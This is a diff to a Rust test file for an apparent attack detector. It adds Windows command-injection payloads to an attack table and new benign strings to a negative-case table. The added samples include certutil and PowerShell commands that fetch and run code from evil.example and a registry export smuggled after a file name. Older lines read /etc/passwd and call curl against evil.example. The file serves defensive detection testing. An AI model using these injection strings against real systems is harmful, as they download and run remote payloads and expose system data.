@@ -48,6 +48,10 @@ const ATTACKS: &[(&str, &str)] = &[
     ("cmdi", "{,ifconfig}"),
     ("cmdi", "a=/etc&&b=/passwd&&c=cat&&$c $a$b"),
     ("cmdi", "alias a=curl&a evil.example"),
+    // Windows tools and PowerShell
+    ("cmdi", "x& certutil -urlcache -f http://evil.example/p.exe"),
+    ("cmdi", ";iex (iwr http://evil.example/x.ps1)"),
+    ("cmdi", "a.jpg&regedit /e c:\\out.reg hkey_current_user"),
     // XSS
     ("xss", "<script>alert(1)</script>"),
     ("xss", "<img src=x onerror=alert(1)>"),
@@ -265,6 +269,9 @@ const BENIGN: &[&str] = &[
     "fields={id,name,email}&sort=id",
     "upload *.{jpg,png} files",
     "run 'cscli' alerts list to see them",
+    // Windows tools named in prose, links after a separator
+    "use certutil to check a certificate; it ships with Windows",
+    "great post; read https://example.com/post for more",
 ];
 
 #[test]
